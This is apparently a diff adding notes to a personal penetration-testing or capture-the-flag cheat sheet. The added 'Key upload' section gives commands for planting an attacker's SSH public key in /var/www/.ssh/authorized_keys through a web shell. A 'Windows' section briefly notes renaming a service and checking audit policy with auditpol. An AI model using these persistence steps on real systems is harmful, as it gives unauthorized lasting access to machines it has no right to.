@@ -69,4 +69,24 @@ Shellcode
 
 may find links in page source
 ================================================================================================
+Key upload 
+================================================================================================
+ssh-keygen -t rsa
+cat ~/.ssh/id_rsa.pub
+copy
+whoami in web shell find home directory
+mkdir /var/www/.ssh
+echo "<key>" >> /var/www/.ssh/authorized_keys
+ssh
+================================================================================================
+Windows
+================================================================================================
+description-less service
+rename
+drag into correct place
+
+auditpol /get /category:* | findstr /i "success failure"
+
+
+
 ```
